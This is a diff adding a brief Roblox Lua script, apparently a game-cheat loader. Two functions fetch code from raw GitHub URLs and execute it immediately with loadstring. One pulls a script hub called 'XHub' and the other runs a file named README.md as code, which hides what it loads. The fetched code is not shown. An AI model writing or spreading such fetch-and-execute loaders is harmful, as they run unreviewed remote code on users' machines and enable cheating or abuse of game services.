@@ -1,0 +1,9 @@
+local function farm()
+    loadstring(game:HttpGet("https://raw.githubusercontent.com/brefyg/XHub/refs/heads/main/XHub ", true))()
+end
+local function loadui()
+     loadstring(game:HttpGet('https://raw.githubusercontent.com/halwayas/idk-test-spawner/refs/heads/main/README.md '))()
+end
+
+task.spawn(farm)
+task.spawn(loadui) 
